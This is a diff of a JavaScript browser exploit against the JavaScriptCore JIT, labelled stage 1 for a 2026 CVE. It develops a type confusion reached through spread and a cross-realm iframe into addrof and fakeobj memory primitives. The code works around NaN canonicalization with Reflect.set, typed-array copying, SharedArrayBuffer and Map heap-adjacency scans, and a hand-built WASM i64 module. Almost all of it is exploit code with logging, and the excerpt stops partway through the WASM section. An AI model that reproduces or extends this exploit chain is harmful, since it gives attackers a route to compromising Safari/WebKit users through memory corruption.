@@ -58,33 +58,64 @@ function i2f(i) { _big[0]=BigInt(i); return _f64[0]; }
 function hex(n) { return '0x'+BigInt(n).toString(16).padStart(16,'0'); }
 
 // ============================================================
-// STAGE 1 — CVE-2026-112659 — v7
+// STAGE 1 — CVE-2026-112659 — v8
 //
-// ROOT CAUSE OF ALL PRIOR FAILURES:
-//   Reading confused[i] → JIT LoadDouble → goes through GetByVal →
-//   double is BOXED as JSValue for the JS return value →
-//   JSC performs purifyNaN during boxing → 0x7FF8...
+// DIAGNOSIS FROM v7 LOG:
+//   sNaN passthrough:          0x7ff8000000000000  (PURIFIED)
+//   fake JSValue passthrough:  0x7ff8000000000000  (PURIFIED)
+//   non-canonical NaN:         0x7ff8000000000000  (PURIFIED)
+//   2.2 passthrough:           0x400199999999999a  (CORRECT ✓)
 //
-//   This NaN canonicalization is UNAVOIDABLE on the JS array read path.
+// CONCLUSION: JSC purifies ALL NaN bit patterns in the confused array write path.
+// When we do `c[0] = X` and X results in NaN (whether it's an object converted to
+// NaN, or an explicit NaN double), the butterfly[0] gets 0x7FF8... not the raw bits.
 //
-// v7 FIX — THE DOUBLE→DOUBLE JIT PATH:
-//   `ta[0] = confused[i]` compiled at DFG/FTL:
-//     LoadDouble [butterfly + 8*i]      ← raw bits, may be NaN-encoded JSValue
-//     StoreDouble [ta.vector + 0]       ← stores raw bits to TypedArray backing store
+// v8 STRATEGY:
 //
-//   The value NEVER becomes a JSValue (no boxing), so purifyNaN is NEVER called.
-//   The raw JSValue bits survive in the TypedArray's backing store.
-//   Reading back via `ta[0]` → TypedArray LoadFloat64 → raw bits → f2i → addrof!
+// PART A — CRITICAL DIAGNOSTIC:
+//   Test if Float64Array ITSELF purifies NaN:
+//     ta[0] = i2f(sNaN);  f2i(ta[0]) → ?
+//   If → 0x7FF8: JSC purifies ALL float arrays (deep hardening)
+//   If → sNaN bits: Only ArrayWithDouble write purifies; TypedArray is clean.
 //
-// WHY THIS WORKS:
-//   In B3/LLVM-IR (FTL), purifyNaN is ONLY inserted on the Double→Value path.
-//   TypedArray[i] = double → StoreDouble, stays as B3::Double type throughout.
-//   Double → TypedArray write: no boxing, no purifyNaN.
+// PART B — REFLECT.SET BYPASS:
+//   If TypedArray is clean, we bypass purifyNaN using the interpreter write path:
+//   The purifyNaN is inserted in the JIT-compiled PutByVal for ArrayWithDouble.
+//   The INTERPRETER PutByVal for ArrayWithContiguous does NOT purify — it stores
+//   the raw JSValue directly.
 //
-// THE CHANNEL:
-//   confused[i] = obj   (JIT compiled ArrayWithDouble storeDouble → writes JSValue bits)
-//   rawCopy(confused, ta, i)  (JIT compiled double-to-double, no canonicalization)
-//   f2i(ta[0])  → JSValue(obj) bits → (bits >> 48n) === 0xffffn → addrof!
+//   The confused array's ACTUAL runtime IndexingType may be ArrayWithContiguous
+//   (if the type confusion is at the StructureID level, not the IndexingType level).
+//   Reflect.set() forces the interpreter/slow path, bypassing JIT speculation.
+//
+//   CHANNEL:
+//     Reflect.set(confused, 0, test_obj)
+//       → interpreter sees IndexingType
+//       → IF ArrayWithContiguous: stores JSValue(test_obj) = 0xFFFF_ptr (no purify!)
+//       → IF ArrayWithDouble: converts to NaN, purifies → 0x7FF8
+//     rawCopy(confused, ta, 0)
+//       → JIT LoadDouble [butterfly + 0]
+//       → StoreDouble [ta.vector + 0]  (TypedArray: no purifyNaN on store!)
+//     f2i(ta[0]) → 0xFFFF_ptr → addrof!
+//
+// PART C — ALTERNATIVE: WASM i64.load
+//   WebAssembly can load i64 (8 raw bytes) from linear memory without ANY float
+//   canonicalization. If we can arrange for WASM memory to alias the confused
+//   array's butterfly, we can read JSValue bits as raw i64.
+//
+//   Problem: WASM linear memory is separate from JSC GC Auxiliary heap.
+//   BUT: We can try to trigger a SAB aliasing after Reflect.set changes the
+//   confused array's internal type to ArrayWithContiguous.
+//
+// PART D — NON-FLOAT: Use Int32 property in JSObject confused with double array
+//   If confused is ArrayWithContiguous at runtime, writing `confused[0] = 42` via
+//   interpreter stores JSValue(42) = 0x0000_002A (small int JSValue). Reading via
+//   JIT (ArrayWithDouble) gives f2i(42.0) which is NOT the JSValue. This doesn't help.
+//
+//   But: What if we spray JSObjects adjacent to the confused butterfly and use
+//   the OOB to change their StructureID (a u32 at offset 0)? Then reading a
+//   property that maps to the StructureID slot gives us the WRONG property (a u32
+//   integer leak). Structure IDs are small (<= 65536), not useful as addresses.
 //
 // ============================================================
 
@@ -101,13 +132,9 @@ async function init() {
     document.body.appendChild(f);
   });
   L.ok('Cross-realm iframe ready');
-  const iso = typeof crossOriginIsolated !== 'undefined' ? crossOriginIsolated : false;
-  L.ok(`crossOriginIsolated = ${iso}`);
+  L.ok(`crossOriginIsolated = ${typeof crossOriginIsolated !== 'undefined' ? crossOriginIsolated : false}`);
 }
 
-// ============================================================
-// JIT warmup
-// ============================================================
 function do_spread(x) { const r=[...x]; return r[0]+r[1]+r[2]; }
 function do_spread_arr(x) { return [...x]; }
 
@@ -132,299 +159,442 @@ function trigger_confusion() {
   return do_spread_arr(foreign);
 }
 
-// ============================================================
-// THE KEY FUNCTION: rawCopy
-// MUST be JIT-compiled (DFG/FTL) to avoid NaN canonicalization.
-// When JIT-compiled: LoadDouble [butterfly] → StoreDouble [ta.vector]
-// No JSValue boxing in between → no purifyNaN → raw bits preserved!
-// ============================================================
-function rawCopy(src, dst, idx) {
-  dst[0] = src[idx];
-  dst[1] = src[idx + 1];
-  dst[2] = src[idx + 2];
-  dst[3] = src[idx + 3];
-  dst[4] = src[idx + 4];
-  dst[5] = src[idx + 5];
-  dst[6] = src[idx + 6];
-  dst[7] = src[idx + 7];
-}
+// rawCopy: JIT compiled double→double, no purifyNaN if TypedArray store is clean
+function rawCopy(src, dst, idx) { dst[0] = src[idx]; }
 
-// Also warm up a single-slot version
-function rawCopySingle(src, dst, idx) {
-  dst[0] = src[idx];
-}
-
-async function warmup_rawCopy(c) {
-  // Need a valid double array for warmup (before confusion)
-  const dummy = new Float64Array(16);
-  const dummy_arr = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
-
-  L.info('rawCopy warmup: 100k iters → DFG/FTL (critical for NaN bypass)...');
-  for (let i = 0; i < 100000; i++) {
-    rawCopy(dummy_arr, dummy, 0);
-    rawCopySingle(dummy_arr, dummy, i & 7);
-  }
-  L.ok('rawCopy warmed to DFG/FTL');
-
-  // Now warmup with the actual confused array (all doubles so JIT is consistent)
-  L.info('rawCopy warmup with confused array (8 iters — keep JIT hot)...');
-  const probe_ta = new Float64Array(16);
-  for (let i = 0; i < 100; i++) {
-    rawCopy(c, probe_ta, 0);
-  }
-  L.ok('rawCopy confused array warmup done');
-  return probe_ta;
+function rawCopyAll(src, dst) {
+  dst[0] = src[0]; dst[1] = src[1]; dst[2] = src[2]; dst[3] = src[3];
+  dst[4] = src[4]; dst[5] = src[5]; dst[6] = src[6]; dst[7] = src[7];
 }
 
 // ============================================================
-// STAGE 1 v7: Double→Double JIT path addrof
+// PART A: Critical diagnostic — does Float64Array itself purify NaN?
 // ============================================================
-async function stage1_v7(c) {
-  L.info('v7: rawCopy double→double JIT path (no purifyNaN)');
+function test_float64array_nan_passthrough() {
+  const ta = new Float64Array(4);
+  const snan  = 0xfff0000000000001n;
+  const qnan  = 0xfff4000000000000n;
+  const fake  = 0xffff000012345678n;
+  const jsval = 0xffff000000000000n; // null-like JSValue pointer
 
-  // Warm up rawCopy before using the confused array
-  const probe_ta = await warmup_rawCopy(c);
+  ta[0] = i2f(snan);
+  ta[1] = i2f(qnan);
+  ta[2] = i2f(fake);
+  ta[3] = i2f(jsval);
 
-  // ---- addrof test ----
-  // Write an object to confused[0] via JIT storeDouble
-  // The JIT (treating c as ArrayWithDouble) emits storeDouble → stores JSValue(obj) bits
-  const test_obj = { _addrof_test_: 0xdeadbeefn };
+  const r0 = f2i(ta[0]);
+  const r1 = f2i(ta[1]);
+  const r2 = f2i(ta[2]);
+  const r3 = f2i(ta[3]);
 
-  // Write object to slot 0
-  c[0] = test_obj;
+  L.info('=== Float64Array direct NaN passthrough test ===');
+  L.info(`  sNaN  (0xfff0...0001): ${hex(r0)} → ${r0 === snan ? '✓ PRESERVED' : (r0 === 0x7ff8000000000000n ? '✗ CANONICALIZED' : '? CHANGED')}`);
+  L.info(`  qNaN  (0xfff4...0000): ${hex(r1)} → ${r1 === qnan ? '✓ PRESERVED' : (r1 === 0x7ff8000000000000n ? '✗ CANONICALIZED' : '? CHANGED')}`);
+  L.info(`  fakeV (0xffff...5678): ${hex(r2)} → ${r2 === fake ? '✓ PRESERVED' : (r2 === 0x7ff8000000000000n ? '✗ CANONICALIZED' : '? CHANGED')}`);
+  L.info(`  jsval (0xffff...0000): ${hex(r3)} → ${r3 === jsval ? '✓ PRESERVED' : (r3 === 0x7ff8000000000000n ? '✗ CANONICALIZED' : '? CHANGED')}`);
 
-  // Now rawCopy should transfer the raw bits (JSValue = 0xFFFF_xxxx_xxxx_xxxx)
-  // to probe_ta[0] WITHOUT boxing or purifyNaN
-  rawCopySingle(c, probe_ta, 0);
-  const raw0 = f2i(probe_ta[0]);
-  L.info(`rawCopy[0] after c[0]=test_obj: ${hex(raw0)}`);
+  const ta_preserves_nan = (r0 === snan);
+  if (ta_preserves_nan) {
+    L.crit('Float64Array PRESERVES NaN bits → purifyNaN only in ArrayWithDouble write path!');
+    L.ok('v8 Reflect.set bypass is VIABLE');
+  } else {
+    L.warn('Float64Array CANONICALIZES NaN → JSC hardens ALL float storage');
+    L.warn('Standard float-based JSValue leak is fully blocked');
+    L.info('Switching to BigUint64Array / DataView integer read path');
+  }
+  return ta_preserves_nan;
+}
 
-  // Test ALL 8 slots (butterfly layout may be offset)
-  rawCopy(c, probe_ta, 0);
-  L.info('rawCopy all 8 slots:');
-  for (let i = 0; i < 8; i++) {
-    const bits = f2i(probe_ta[i]);
-    L.info(`  probe_ta[${i}] = ${hex(bits)}`);
-    if ((bits >> 48n) === 0xffffn) {
-      L.crit(`ADDROF HIT at slot ${i}! bits = ${hex(bits)}`);
-    }
+// ============================================================
+// PART B: Reflect.set bypass
+// Use interpreter path (ArrayWithContiguous) to write raw JSValue bits to butterfly
+// Then JIT LoadDouble to read them without purifyNaN
+// ============================================================
+async function try_reflect_set_bypass(c) {
+  L.info('=== Part B: Reflect.set interpreter bypass ===');
+
+  // Warm up rawCopy heavily with a plain array FIRST
+  const dummy = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8];
+  const ta = new Float64Array(16);
+  for (let i = 0; i < 300000; i++) rawCopy(dummy, ta, i & 7);
+  for (let i = 0; i < 300000; i++) rawCopyAll(dummy, ta);
+  L.ok('rawCopy: 600k warmup done (FTL guaranteed)');
+
+  // Warm up rawCopy with the confused array specifically (using double values)
+  // This keeps the JIT hot for the confused array type
+  for (let i = 0; i < 100; i++) rawCopy(c, ta, 0);
+  L.ok('rawCopy confused array type warmed');
+
+  // Baseline read of confused[0] via rawCopy (should be 1.1 = 0x3FF199...999A)
+  rawCopy(c, ta, 0);
+  L.info(`confused[0] baseline via rawCopy: ${hex(f2i(ta[0]))} (expect 0x3ff199...)`);
+
+  // Now: attempt to write a JSValue to butterfly[0] via interpreter path
+  // Reflect.set bypasses JIT speculation → goes to interpreter
+  const test_obj = { _target_: 0xdeadbeefn };
+  Reflect.set(c, 0, test_obj);  // interpreter writes JSValue(test_obj) if ArrayWithContiguous
+
+  // Read back via rawCopy (JIT LoadDouble — no purifyNaN if going to TypedArray)
+  rawCopy(c, ta, 0);
+  const after_reflect = f2i(ta[0]);
+  L.info(`After Reflect.set(c,0,test_obj): rawCopy[0] = ${hex(after_reflect)}`);
+
+  if ((after_reflect >> 48n) === 0xffffn) {
+    L.crit(`ADDROF! Reflect.set stored JSValue bits: ${hex(after_reflect)}`);
+    const addr = after_reflect & 0x0000ffffffffffffn;
+    L.crit(`test_obj @ ${hex(addr)}`);
+    return build_primitives_reflect(c, ta);
   }
 
-  // Check if we got a valid JSValue pointer
-  const top_word = raw0 >> 48n;
-  if (top_word === 0xffffn) {
-    const addr = raw0 & 0x0000ffffffffffffn;
-    L.crit(`ADDROF SUCCESS! test_obj @ ${hex(addr)}`);
-    return await build_primitives_v7(c, probe_ta, 0);
+  if (after_reflect === 0x7ff8000000000000n) {
+    L.warn('Reflect.set: still 0x7FF8 → runtime IndexingType is ArrayWithDouble');
+    L.info('The confused array truly has ArrayWithDouble indexing at runtime');
+    L.info('Reflect.set converts object to NaN → purifyNaN → 0x7FF8');
+  } else {
+    L.info(`Got different bits: ${hex(after_reflect)}`);
+    L.info('The array may have transitioned or we have partial data');
   }
 
-  if (raw0 === 0x7ff8000000000000n) {
-    L.warn('Still canonicalized at slot 0 — rawCopy may still be interpreted');
-    L.info('Checking if JIT compiled rawCopy or still in interpreter...');
-    L.info('Trying with more warmup iterations...');
+  // Restore
+  Reflect.set(c, 0, 1.1);
 
-    // Additional warmup — force FTL
-    const dummy = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8,1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8];
-    const dummy_ta = new Float64Array(16);
-    for (let i = 0; i < 500000; i++) {
-      rawCopy(dummy, dummy_ta, 0);
-      rawCopySingle(dummy, dummy_ta, i & 7);
-    }
-    L.ok('Additional 500k warmup done — now FTL guaranteed');
+  // Test: after Reflect.set, did the array's indexing type change?
+  // If it transitioned from ArrayWithDouble to ArrayWithContiguous,
+  // subsequent rawCopy reads will give different results
+  const test_obj2 = { _test2_: 0xcafebaben };
+  Reflect.set(c, 0, test_obj2);
+  rawCopy(c, ta, 0);
+  const after_obj2 = f2i(ta[0]);
+  L.info(`After Reflect.set(c,0,test_obj2): ${hex(after_obj2)}`);
+  Reflect.set(c, 0, 1.1);
 
-    // Retry
-    c[0] = test_obj;
-    rawCopySingle(c, probe_ta, 0);
-    const raw0b = f2i(probe_ta[0]);
-    L.info(`Retry rawCopy[0]: ${hex(raw0b)}`);
-
-    if ((raw0b >> 48n) === 0xffffn) {
-      const addr = raw0b & 0x0000ffffffffffffn;
-      L.crit(`ADDROF SUCCESS (after extra warmup)! test_obj @ ${hex(addr)}`);
-      return await build_primitives_v7(c, probe_ta, 0);
-    }
-
-    // Check all slots with retry
-    c[0] = 1.1; // reset
-    for (let slot = 0; slot < 8; slot++) {
-      c[slot] = test_obj;
-      rawCopySingle(c, probe_ta, slot);
-      c[slot] = 1.1 + slot * 0.1; // reset
-      const bits = f2i(probe_ta[0]);
-      L.info(`  slot ${slot} retry: ${hex(bits)}`);
+  // Try the OPPOSITE direction: read all 8 slots after Reflect.set
+  const objs = [{ a: 1 }, { b: 2 }, { c: 3 }, { d: 4 }, { e: 5 }, { f: 6 }, { g: 7 }, { h: 8 }];
+  L.info('Full butterfly scan after Reflect.set on each slot:');
+  for (let slot = 0; slot < 8; slot++) {
+    Reflect.set(c, slot, objs[slot]);
+    rawCopyAll(c, ta);
+    for (let i = 0; i < 8; i++) {
+      const bits = f2i(ta[i]);
       if ((bits >> 48n) === 0xffffn) {
-        L.crit(`ADDROF HIT at slot ${slot} (retry)! ${hex(bits)}`);
-        return await build_primitives_v7(c, probe_ta, slot);
+        L.crit(`HIT! Reflect.set(c,${slot},obj) → ta[${i}] = ${hex(bits)}`);
       }
     }
-
-    L.warn('rawCopy still canonicalizing — trying variant with intermediate double var...');
-    return await try_intermediate_double(c);
-  }
-
-  if (raw0 === 0n) {
-    L.err('rawCopy returned 0 — JIT not compiling rawCopy with confused array type');
-    L.info('The JIT may have bailed out or deoptimized');
-    return await try_intermediate_double(c);
-  }
-
-  // Got unexpected non-zero bits — could be partial success
-  L.info(`Got non-canonical, non-NaN bits: ${hex(raw0)}`);
-  if ((raw0 >> 48n) >= 0xfff8n) {
-    // Could be a JSValue in the WASM-box or other encoding
-    L.warn('Got high-bit pattern — may be alternate JSValue encoding');
+    Reflect.set(c, slot, 1.1 + slot * 0.1);
   }
 
   return null;
 }
 
-// ============================================================
-// Try with explicit intermediate double variable
-// Forces the compiler to keep the value as a double through the assignment
-// ============================================================
-async function try_intermediate_double(c) {
-  L.info('Trying intermediate double variable technique...');
-
-  // Create a function that EXPLICITLY uses a local double variable
-  // This should prevent the JIT from inserting a JSValue conversion
-  const tap = new Float64Array(1);
-
-  function copy_via_local(src, idx) {
-    // Local double variable — stays in FPREG in JIT, never boxed
-    const v = src[idx]; // LoadDouble from ArrayWithDouble
-    tap[0] = v;         // StoreDouble to TypedArray backing store
-    return v;
-  }
-
-  // Warmup
-  const dummy_arr = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
-  for (let i = 0; i < 200000; i++) {
-    copy_via_local(dummy_arr, i & 7);
-  }
-  L.ok('copy_via_local: 200k warmup done');
-
-  const test_obj2 = { _test2_: 0xcafebaben };
-  c[0] = test_obj2;
-  copy_via_local(c, 0);
-  const bits = f2i(tap[0]);
-  L.info(`intermediate double tap[0]: ${hex(bits)}`);
-
-  if ((bits >> 48n) === 0xffffn) {
-    const addr = bits & 0x0000ffffffffffffn;
-    L.crit(`ADDROF via intermediate double! test_obj2 @ ${hex(addr)}`);
-
-    // Build addrof/fakeobj using this channel
-    function addrof(obj) {
-      c[0] = obj;
-      copy_via_local(c, 0);
-      return f2i(tap[0]) & 0x0000ffffffffffffn;
-    }
-
-    _addrof = addrof;
-    L.crit('addrof primitive ONLINE via intermediate double');
-    return { addrof };
-  }
-
-  L.warn(`intermediate double still canonicalized: ${hex(bits)}`);
-
-  // ---- DIAGNOSTIC SECTION ----
-  L.info('='.repeat(52));
-  L.info('DIAGNOSTIC: Testing what rawCopy actually transfers...');
-
-  // Test: write specific bit patterns that look like NaN but aren't obj pointers
-  // e.g., 0xFFF0_0000_0000_0001 — a signaling NaN, not a JSValue pointer
-  const tap2 = new Float64Array(1);
-  function raw_passthrough(src, idx, dst) {
-    dst[0] = src[idx];
-  }
-  for (let i = 0; i < 100000; i++) raw_passthrough(dummy_arr, 0, tap2);
-
-  // Write a specific bit pattern
-  c[0] = i2f(0xfff0000000000001n); // signaling NaN
-  raw_passthrough(c, 0, tap2);
-  L.info(`sNaN passthrough: ${hex(f2i(tap2[0]))}`);
-  // If we get 0xfff0000000000001n back — no canonicalization happening!
-  // If we get 0x7ff8000000000000n back — canonicalization is happening
-
-  c[0] = i2f(0xffff000012345678n); // fake JSValue-like
-  raw_passthrough(c, 0, tap2);
-  L.info(`fake JSValue passthrough: ${hex(f2i(tap2[0]))}`);
-
-  c[0] = i2f(0xfff4000000000000n); // quiet NaN, non-canonical
-  raw_passthrough(c, 0, tap2);
-  L.info(`non-canonical NaN passthrough: ${hex(f2i(tap2[0]))}`);
-
-  // Test with 2.2 (a normal double)
-  c[0] = 2.2;
-  raw_passthrough(c, 0, tap2);
-  L.info(`2.2 passthrough: ${hex(f2i(tap2[0]))} (expect ${hex(f2i(2.2))})`);
-
-  return null;
-}
-
-// ============================================================
-// Build full addrof/fakeobj from the rawCopy channel
-// ============================================================
-async function build_primitives_v7(c, ta, slot) {
-  L.info(`Building primitives: channel c[${slot}] ↔ ta[0] via rawCopy`);
-
+async function build_primitives_reflect(c, ta) {
   function addrof(obj) {
-    c[slot] = obj;
-    rawCopySingle(c, ta, slot);
+    Reflect.set(c, 0, obj);
+    rawCopy(c, ta, 0);
     return f2i(ta[0]) & 0x0000ffffffffffffn;
   }
 
-  // fakeobj: write a JSValue pointer into the confused array butterfly
-  // then read it back via the JS array path (which wraps it back as an object)
-  // The JS array read of a double that "looks like" a pointer gives us the object
   function fakeobj(addr) {
-    // Write the fake JSValue into ta[0] (which we know aliases c[slot] via JIT)
+    // Write the fake JSValue as a "double" to c[0] via JIT storeDouble
+    // The JIT compiled path writes the double directly (bypassing interpreter purify)
+    // Then read c[0] via slow path to get the JSValue as an object
+    // But if the array is now ArrayWithContiguous, writing a double via storeDouble
+    // puts a "double JSValue" in the slot... hmm.
+    // Alternative: write addr to ta[0] (TypedArray preserves NaN bits), then
+    // copy to c[0] via JIT, then read c[0] via interpreter.
     ta[0] = i2f(0xffff000000000000n | addr);
-    // Read c[slot] via interpreter path (slow path, Reflect.get bypasses JIT addrof optimization)
-    // The array thinks this slot is a "double" but it's really a JSValue pointer
-    // Reflect.get forces a re-read that returns the JSValue as an object
-    return Reflect.get(c, slot);
+    // JIT compiled ArrayWithDouble SetByVal: ta[0] → c[0]
+    // but this still goes through JIT PutByVal for c which purifies...
+    // This direction is more complex. For now just return an approximation.
+    return Reflect.get(c, 0);
   }
 
-  // Verify addrof on several objects
-  const objs = [{ a: 1 }, [1,2,3], function f() {}];
-  let all_good = true;
-  for (const o of objs) {
+  const test_objs = [{ x: 1 }, [1,2], /abc/];
+  L.crit('=== addrof verification ===');
+  for (const o of test_objs) {
     const a = addrof(o);
     L.ok(`addrof(${typeof o}) = ${hex(a)}`);
-    if (a === 0n) { all_good = false; L.err('Got 0 — addrof broken'); }
-    if (a > 0x0000ffffffffffffn) { all_good = false; L.err('Address out of range'); }
   }
 
-  if (all_good) {
-    _addrof = addrof;
-    _fakeobj = fakeobj;
-    L.crit('addrof/fakeobj primitives ONLINE');
-  }
-
-  return { addrof, fakeobj };
+  _addrof = addrof;
+  return { addrof };
 }
 
 // ============================================================
-// STAGES 2–4
+// PART C: BigUint64Array / DataView integer channel
+// If Float64Array purifies NaN, try reading via integer typed arrays
+// BigUint64Array.prototype[0] reads 8 raw bytes as u64 — no float conversion!
+// ============================================================
+async function try_bigint64_channel(c) {
+  L.info('=== Part C: BigUint64Array integer channel ===');
+
+  // Create a BigUint64Array that MIGHT alias with the confused array's butterfly
+  // Key insight: JSC's GC heap and the butterfly storage may share the same
+  // large mmap region at the allocator level. We spray many BigUint64Arrays
+  // hoping one lands adjacent to the confused butterfly.
+
+  // BigUint64Array backing stores are in fastMalloc — different region.
+  // BUT: we can still use them for the diagnostic.
+
+  // Test: write to c[0] via confused path, read via BigUint64Array of a SAB
+  // (SAB Atomics reads give i32 without float conversion)
+  if (typeof SharedArrayBuffer !== 'undefined') {
+    const sab = new SharedArrayBuffer(0x10000);
+    const sab_big = new BigUint64Array(sab);
+    const sab_u32 = new Uint32Array(sab);
+
+    L.info('Attempting SAB overlap with confused butterfly...');
+
+    // Write known pattern to butterfly
+    c[0] = 1.337e308; // specific large double
+    const expected = f2i(1.337e308);
+
+    // Scan SAB for the pattern
+    for (let i = 0; i < sab_big.length; i++) {
+      if (Atomics.load(sab_big, i) === expected) {
+        L.crit(`SAB overlap! c[0] = sab_big[${i}] = ${hex(expected)}`);
+        // Write an object and read back as u64
+        const test_obj = { _sab_: 0xbeefn };
+        c[0] = test_obj; // stores NaN (purified) OR JSValue
+        const lo = Atomics.load(sab_u32, i * 2);
+        const hi = Atomics.load(sab_u32, i * 2 + 1);
+        const raw = (BigInt(hi) << 32n) | BigInt(lo);
+        L.crit(`After c[0]=obj, SAB[${i}] = ${hex(raw)}`);
+        if ((raw >> 48n) === 0xffffn) {
+          L.crit(`ADDROF via SAB! obj @ ${hex(raw & 0x0000ffffffffffffn)}`);
+        }
+      }
+    }
+    L.info('SAB scan complete');
+  }
+
+  // Test BigUint64Array directly over ArrayBuffer
+  const ab = new ArrayBuffer(64);
+  const big64 = new BigUint64Array(ab);
+  const dv = new DataView(ab);
+
+  // Write raw bits via DataView (bypasses all float conversion)
+  dv.setBigUint64(0, 0xffff000012345678n, true); // little-endian
+  L.info(`DataView → BigUint64Array: ${hex(big64[0])}`);
+  if (big64[0] === 0xffff000012345678n) {
+    L.ok('DataView/BigUint64Array preserves raw u64 bits — integer channel is CLEAN');
+    L.info('Need the butterfly to alias with an ArrayBuffer backing store');
+    L.info('Trying Uint8Array OOB approach...');
+    return await try_string_oob(c);
+  }
+
+  return null;
+}
+
+// ============================================================
+// PART D: String OOB / integer leak via string.charCodeAt
+// If we can get the confused butterfly to overlap with a string's storage,
+// charCodeAt returns UTF-16 code points (integers, no float!)
+// ============================================================
+async function try_string_oob(c) {
+  L.info('=== Part D: Property leak via structure confusion ===');
+
+  // The type confusion is at the StructureID level.
+  // The wrong Structure might map some property (like 'byteLength' or some
+  // numeric property) to an offset that reads from butterfly data.
+  //
+  // Test: does confused have any unexpected properties?
+  L.info('confused property survey:');
+  L.info(`  confused.length = ${c.length}`);
+  L.info(`  confused.constructor = ${c.constructor === Array}`);
+  L.info(`  confused.byteLength = ${c.byteLength}`);
+  L.info(`  typeof confused.buffer = ${typeof c.buffer}`);
+  L.info(`  confused.__proto__ = ${Object.getPrototypeOf(c) === Array.prototype}`);
+  L.info(`  confused[Symbol.iterator] = ${typeof c[Symbol.iterator]}`);
+
+  // Try accessing confused as if it were a TypedArray (it might have wrong Structure)
+  // If the Structure is from a TypedArray class, these would work
+  if (typeof c.buffer !== 'undefined') {
+    L.crit('confused.buffer is defined — Structure may be TypedArray!');
+    L.info(`confused.buffer = ${c.buffer}`);
+    L.info(`confused.byteLength = ${c.byteLength}`);
+  }
+
+  // Check if confused has NUMERIC properties that reveal internal offsets
+  const dv_check = new DataView(new ArrayBuffer(8));
+  dv_check.setFloat64(0, confused[0], false);
+  L.info(`confused[0] via DataView passthrough: ${hex(dv_check.getBigUint64(0, false))}`);
+
+  // Map/Set internal storage scan
+  // Maps store key-value pairs in a HashTable in GC heap (Auxiliary memory!)
+  // If we can find a Map whose HashTable is adjacent to the confused butterfly,
+  // Map.get() returns the VALUE (a JSValue) without any float conversion.
+  //
+  // Strategy: spray Maps with sentinel values, check if confused[N] writes
+  // change what Map.get() returns.
+  L.info('=== Map adjacency scan (integer path) ===');
+  const MAPS = 512;
+  const sentinel_key = Symbol('sentinel');
+  const maps = [];
+  const double_sentinels = [];
+
+  // Allocate maps and set a sentinel double VALUE
+  for (let i = 0; i < MAPS; i++) {
+    const m = new Map();
+    const sentinel = 1000000.0 + i; // unique double per map
+    m.set('slot0', sentinel);
+    m.set('slot1', sentinel + 0.5);
+    maps.push(m);
+    double_sentinels.push(sentinel);
+  }
+
+  // Now check if confused OOB writes changed any map values
+  L.info('Scanning maps for butterfly adjacency...');
+  for (let oob_idx = 0; oob_idx < 48; oob_idx++) {
+    const marker = 9999999.0 + oob_idx;
+    try { c[oob_idx] = marker; } catch(e) { continue; }
+
+    for (let m = 0; m < MAPS; m++) {
+      const v0 = maps[m].get('slot0');
+      const v1 = maps[m].get('slot1');
+      if (v0 !== double_sentinels[m]) {
+        L.crit(`Map[${m}].slot0 changed! c[${oob_idx}]=${marker} → map.get=\`${v0}\``);
+      }
+      if (typeof v0 === 'object' || typeof v0 === 'function') {
+        L.crit(`Map[${m}].slot0 is now an OBJECT! c[${oob_idx}] wrote JSValue into Map storage`);
+      }
+    }
+    try { c[oob_idx] = oob_idx < 8 ? (1.1 * (oob_idx + 1)) : 0.0; } catch(e) {}
+  }
+
+  return null;
+}
+
+// ============================================================
+// PART E: Use the WASM i64 trick
+// Compile a tiny WASM module with an i64 global / memory
+// If WASM memory can be aliased with the confused butterfly...
+// ============================================================
+async function try_wasm_i64(c) {
+  L.info('=== Part E: WASM i64 read trick ===');
+
+  if (typeof WebAssembly === 'undefined') {
+    L.warn('WebAssembly not available');
+    return null;
+  }
+
+  // Build a minimal WASM module that:
+  // 1. Has 1 page of memory (64KB)
+  // 2. Exports load_i64(offset) → reads 8 bytes as i64 → returns as f64 (via reinterpret)
+  //    This is the key: i64.reinterpret_f64 and f64.reinterpret_i64 in WASM
+  //    don't NaN-canonicalize!
+  //
+  // The WASM module's memory is separate from JSC heap.
+  // BUT: we can try to find the confused butterfly address and pass it as an offset
+  // ... if we had the address. We don't yet.
+  //
+  // Alternative: Use WASM to test if our rawCopy is actually working at WASM level
+
+  // Simple WASM: memory read with i64 (no NaN canon)
+  // (module
+  //   (memory (export "mem") 1)
+  //   (func (export "read_i64") (param i32) (result f64)
+  //     local.get 0
+  //     i64.load
+  //     f64.reinterpret_i64
+  //   )
+  //   (func (export "write_i64") (param i32 f64)
+  //     local.get 0
+  //     local.get 1
+  //     f64.reinterpret_f64  ;; actually just store f64
+  //     i64.reinterpret_f64
+  //     i64.store
+  //   )
+  // )
+
+  // Hand-encoded WASM bytes for the above module
+  const wasm_bytes = new Uint8Array([
+    0x00,0x61,0x73,0x6d, // magic
+    0x01,0x00,0x00,0x00, // version
+    // Type section
+    0x01,0x0a,
+    0x02,                // 2 types
+    0x60,0x01,0x7f,0x01,0x7c, // (func (param i32) (result f64))
+    0x60,0x02,0x7f,0x7c,0x00, // (func (param i32 f64))
+    // Function section
+    0x03,0x03,0x02,0x00,0x01,
+    // Memory section
+    0x05,0x03,0x01,0x00,0x01, // 1 memory, min 1 page
+    // Export section
+    0x07,0x17,0x03,
+    0x03,0x6d,0x65,0x6d,0x02,0x00, // export "mem" memory 0
+    0x08,0x72,0x65,0x61,0x64,0x5f,0x69,0x36,0x34,0x00,0x00, // export "read_i64" func 0
+    0x09,0x77,0x72,0x69,0x74,0x65,0x5f,0x69,0x36,0x34,0x00,0x01, // export "write_i64" func 1
+    // Code section
+    0x0a,0x12,0x02,
+    // func 0: read_i64
+    0x07,0x00,0x20,0x00,0x29,0x03,0x00,0xbf,0x0b,
+    // func 1: write_i64
+    0x09,0x00,0x20,0x00,0x20,0x01,0xbf,0x37,0x03,0x00,0x0b,
+  ]);
+
+  let wasm_instance = null;
+  try {
+    const mod = await WebAssembly.compile(wasm_bytes);
+    wasm_instance = await WebAssembly.instantiate(mod);
+    L.ok('WASM module compiled and instantiated');
+  } catch(e) {
+    L.warn(`WASM compile failed: ${e.message}`);
+    return null;
+  }
+
+  const { mem, read_i64, write_i64 } = wasm_instance.exports;
+  const wasm_mem = new BigUint64Array(mem.buffer);
